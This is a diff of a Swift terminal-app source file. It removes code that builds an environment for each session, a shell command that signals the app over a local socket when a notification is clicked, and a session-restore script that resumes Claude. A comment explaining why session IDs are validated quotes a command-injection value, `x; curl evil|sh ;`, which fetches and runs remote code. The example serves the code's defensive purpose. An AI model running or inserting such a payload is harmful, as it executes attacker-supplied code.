@@ -245,53 +245,6 @@ final class GhosttySurfaceNSView: NSView {
 
     required init?(coder: NSCoder) { fatalError("unsupported") }
 
-    /// The identity every Planchette terminal carries into its processes.
-    ///
-    /// Shared with `Durable`: a tmux pane does **not** inherit these from the
-    /// client that created its session. tmux starts one server for all sessions,
-    /// the server keeps the environment of whichever client started it, and
-    /// `update-environment` only refreshes a fixed list that ours are not on — so
-    /// without passing them per session (`new-session -e`), every durable
-    /// terminal would report as the *first* one: its hook events, its task line,
-    /// its notifications and the CLI's "this terminal" default.
-    static func planchetteEnvironment(sessionID: UUID) -> [(key: String, value: String)] {
-        [
-            ("PLANCHETTE_SESSION", sessionID.uuidString),
-            ("PLANCHETTE_SOCKET", HookServer.socketPath),
-            // Notification tools (e.g. peon-ping/OpenPeon) run this on click so
-            // the right terminal comes to front via our hook socket. Resolves the
-            // socket at click time, not at terminal creation: in a durable
-            // terminal this outlives the app instance that set it, so a stale
-            // path must fall back to the pointer. A failed send — not a missing
-            // file — is the signal to move on, because a killed instance leaves
-            // its socket file behind.
-            ("PEON_CLICK_COMMAND",
-             clickCommand(
-                sessionID: sessionID, socketPath: HookServer.socketPath,
-                pointerPath: HookServer.socketPointerURL.path)),
-            // So an agent in this terminal can drive Planchette (see skills/planchette).
-            ("PLANCHETTE_CLI", HookInstaller.cliURL.path),
-        ]
-    }
-
-    /// The shell line a notification tool runs when its banner is clicked: it
-    /// tells the app to bring this terminal to the front.
-    ///
-    /// Both paths are single-quoted. They come from the user's home (or from
-    /// `PLANCHETTE_STATE_DIR`), and a path with a space in it split the unquoted
-    /// `cat` into two arguments, so the click silently did nothing. The socket must
-    /// be a real socket (not a symlink) this user owns before an event is sent to it
-    /// — the same rule as the hook script, for the same reason: the default path is
-    /// in /tmp.
-    static func clickCommand(sessionID: UUID, socketPath: String, pointerPath: String) -> String {
-        "E='{\"planchette_session\":\"\(sessionID.uuidString)\","
-            + "\"event\":{\"hook_event_name\":\"PlanchetteFocus\"}}';"
-            + " for T in \(Durable.singleQuoted(socketPath))"
-            + " \"$(cat \(Durable.singleQuoted(pointerPath)) 2>/dev/null)\";"
-            + " do [ ! -L \"$T\" ] && [ -S \"$T\" ] && [ -O \"$T\" ] || continue;"
-            + " printf '%s' \"$E\" | nc -U \"$T\" >/dev/null 2>&1 && break; done"
-    }
-
     func destroySurface() {
         closed = true
         if let surface { ghostty_surface_free(surface) }
@@ -1066,82 +1019,6 @@ extension GhosttySurfaceNSView: NSTextInputClient {
         return window.convertToScreen(convert(bounds, to: nil))
     }
     func characterIndex(for point: NSPoint) -> Int { 0 }
-}
-
-/// Builds the shell input replayed into a terminal when a session is restored.
-/// Pure and side-effect free so it can be unit-tested.
-enum RestoreCommand {
-    /// The test in the resume chain that says "the Claude before me was put to sleep" (exit 143,
-    /// SIGTERM). fish has no `$?` — it rejects the whole line when it reads one, so nothing on it
-    /// would run — and names the status `$status`. Every other shell the line can land in is POSIX
-    /// enough for `$?`.
-    static func endedBySleep(shell: String?) -> String {
-        let name = shell.map { ($0 as NSString).lastPathComponent }
-        return name == "fish" ? "test $status -eq 143" : "[ $? -eq 143 ]"
-    }
-
-    static func input(
-        hasScrollback: Bool,
-        scrollbackPath: String,
-        startupCommand: String?,
-        claudeSessionID: String?,
-        resumeClaude: Bool,
-        pendingInput: String? = nil,
-        shell: String? = ProcessInfo.processInfo.environment["SHELL"]
-    ) -> String? {
-        var commands: [String] = []
-        let willResumeClaude = resumeClaude && claudeSessionID != nil
-
-        // Replay the saved scrollback (plain text) so the history is back.
-        // `clear` wipes the injected command line, leaving just the history.
-        // Skip it when we're resuming Claude: `claude --resume` redraws the
-        // conversation itself, and the captured buffer would just be a snapshot
-        // of its full-screen TUI.
-        if hasScrollback && !willResumeClaude {
-            let escaped = scrollbackPath.replacingOccurrences(of: "'", with: "'\\''")
-            commands.append("clear; cat '\(escaped)' 2>/dev/null")
-        }
-        let hasStartup = !(startupCommand ?? "").isEmpty
-        if let startup = startupCommand, hasStartup {
-            commands.append(startup)
-        }
-        if willResumeClaude, let claudeID = claudeSessionID {
-            // Resume THIS terminal's exact conversation; if that fails, fall back
-            // to Claude's interactive session picker so the user can still choose
-            // their conversation, and only then to a fresh session — so a Claude
-            // session is essentially never lost. Never `claude --continue`: it
-            // resumes the folder's most recent conversation, which may belong to
-            // a different terminal.
-            //
-            // claudeID is interpolated into an executed shell line and its source
-            // (a transcript filename, or a hook-recorded id) is not trusted. A
-            // real session id is only letters, digits and hyphens; anything else
-            // (a crafted `x; curl evil|sh ;` transcript name) drops to Claude's
-            // interactive picker rather than running attacker-controlled text.
-            let idIsSafe = !claudeID.isEmpty
-                && claudeID.allSatisfy { $0.isLetter || $0.isNumber || $0 == "-" }
-            // Exit 143 is SIGTERM — Planchette putting an idle Claude to sleep (`ClaudeSleep`):
-            // the chain stops there instead of opening the picker and a fresh session, each of
-            // which would hold the memory the sleep just freed.
-            let asleep = endedBySleep(shell: shell)
-            if idIsSafe {
-                commands.append(
-                    "claude --resume \(claudeID) || \(asleep) || claude --resume || \(asleep) || claude")
-            } else {
-                commands.append("claude --resume || \(asleep) || claude")
-            }
-        }
-
-        var script = commands.isEmpty ? "" : commands.joined(separator: "\n") + "\n"
-        // Best-effort: re-type unsent input at the prompt WITHOUT a newline, so
-        // it sits there ready to edit and nothing runs. Only for a plain shell —
-        // if we're launching Claude or a startup command, the input would land
-        // in the wrong place.
-        if !willResumeClaude, !hasStartup, let pending = pendingInput, !pending.isEmpty {
-            script += pending
-        }
-        return script.isEmpty ? nil : script
-    }
 }
 
 /// Keeps terminal NSViews alive independent of SwiftUI view lifecycles —
